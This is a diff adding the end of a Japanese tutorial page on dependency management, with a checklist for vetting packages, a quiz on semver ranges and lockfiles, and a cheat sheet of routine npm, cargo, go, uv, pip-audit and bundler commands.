+                  title: "入れる前",
+                  items: [
+                    "名前のつづりを確かめる（公式ドキュメントからコピーする）",
+                    "メンテナンスされているか、ダウンロード数や最終更新日、リポジトリを確認",
+                    "小さな機能のために大きな依存を増やさない（標準ライブラリで足りないか）"
+                  ]
+                },
+                {
+                  title: "入れた後",
+                  items: [
+                    "<code>npm audit</code> / <code>pip-audit</code> / <code>cargo audit</code> / <code>govulncheck</code> で既知の脆弱性を検査",
+                    "CI ではロックファイルどおりに入れる（<code>npm ci</code>）",
+                    "インストール時スクリプトを止める選択肢: <code>npm ci --ignore-scripts</code>（必要なパッケージが動くか確認してから）",
+                    "社内では、許可したパッケージだけを通すプロキシやミラーを使う方法もある"
+                  ]
+                }
+              ]
+            }
+          ]
+        },
+
+        // ---------------------------------------------------------------
+        {
+          navTitle: "クイズ & チートシート",
+          titleHtml: "理解度クイズ &amp; 依存管理チートシート",
+          leadHtml: "ここまでの振り返りと、言語ごとの依存管理コマンドの早見表です。",
+          blocks: [
+            {
+              type: "quiz",
+              title: "依存関係とバージョン 理解度クイズ",
+              questions: [
+                {
+                  q: "Q1. semver で、互換性を保ったまま新しい関数を追加したときに上げるのは？",
+                  options: ["MAJOR", "MINOR", "PATCH", "何も上げない"],
+                  ans: 1,
+                  exp: "互換性のある機能追加は MINOR、互換性のあるバグ修正は PATCH、互換性を壊す変更は MAJOR です。"
+                },
+                {
+                  q: "Q2. npm の <code>^1.2.3</code> に一致しないのは？",
+                  options: ["1.2.3", "1.2.10", "1.9.0", "2.0.0"],
+                  ans: 3,
+                  exp: "<code>^1.2.3</code> は 1.2.3 以上 2.0.0 未満です。MAJOR が変わる 2.0.0 は含みません。"
+                },
+                {
+                  q: "Q3. npm の <code>^0.2.3</code> が許す範囲は？",
+                  options: ["0.2.3 以上 1.0.0 未満", "0.2.3 以上 0.3.0 未満", "0.2.3 だけ", "すべての 0.x"],
+                  ans: 1,
+                  exp: "0.x は初期開発中とみなされ、^ は最初の 0 でない桁（ここでは 2）を MAJOR のように扱います。"
+                },
+                {
+                  q: "Q4. ロックファイルをコミットする主な目的は？",
+                  options: ["パッケージを速くダウンロードするため", "誰がいつインストールしても同じ版・同じ中身を再現するため", "脆弱性を自動で直すため", "package.json を不要にするため"],
+                  ans: 1,
+                  exp: "範囲指定だけだと日によって入る版が変わります。ロックファイルは実際の版とハッシュを記録して再現性を保ちます。"
+                },
+                {
+                  q: "Q5. CI で、ロックファイルどおりにだけ依存を入れる npm のコマンドは？",
+                  options: ["npm install", "npm update", "npm ci", "npm audit"],
+                  ans: 2,
+                  exp: "<code>npm ci</code> はロックファイルに従って入れ、package.json と食い違うとエラーで止まります。"
+                },
+                {
+                  q: "Q6. 2 つのライブラリが log の 1 系と 2 系をそれぞれ要求したとき、Python（pip）で起きやすいことは？",
+                  options: ["両方の版が自動で入る", "1 つの環境に 1 つの版しか入れられないので、依存の解決エラーになる", "新しい方が勝手に選ばれて必ず動く", "警告だけ出る"],
+                  ans: 1,
+                  exp: "Python の 1 つの環境には同じパッケージを 1 つの版しか入れられません。npm は入れ子で別の版を置けます。"
+                }
+              ]
+            },
+            {
+              type: "cheatsheet",
+              heading: "依存管理チートシート",
+              leftHeader: "やりたいこと",
+              rightHeader: "コマンド（クリックでコピー）",
+              rows: [
+                ["ロックファイルどおりに入れる（npm）", "CI 向け", "npm ci"],
+                ["更新できる依存を確認（npm）", "Current / Wanted / Latest", "npm outdated"],
+                ["範囲内で更新（npm）", "package.json の範囲は変えない", "npm update"],
+                ["依存の木を見る（npm）", "なぜ入っているか", "npm ls lodash"],
+                ["なぜその版か（npm）", "依存元をたどる", "npm explain lodash"],
+                ["脆弱性の検査（npm）", "本番の依存だけ", "npm audit --omit=dev"],
+                ["公開されている版の一覧（npm）", "レジストリ", "npm view lodash versions"],
+                ["Rust の依存を更新", "Cargo.lock を更新", "cargo update"],
+                ["Go の依存を最新の MINOR / PATCH に", "go.mod を更新", "go get -u ./..."],
+                ["Python の依存を固定して同期（uv）", "uv.lock どおり", "uv sync --locked"],
+                ["Python の脆弱性検査", "pip-audit", "pip-audit"],
+                ["Ruby の依存を 1 つだけ更新", "Bundler", "bundle update --conservative rails"]
+              ]
+            }
+          ]
+        }
+      ]
+    };
+  </script>
+  <script src="../assets/guide-engine.js"></script>
+</body>
+</html>
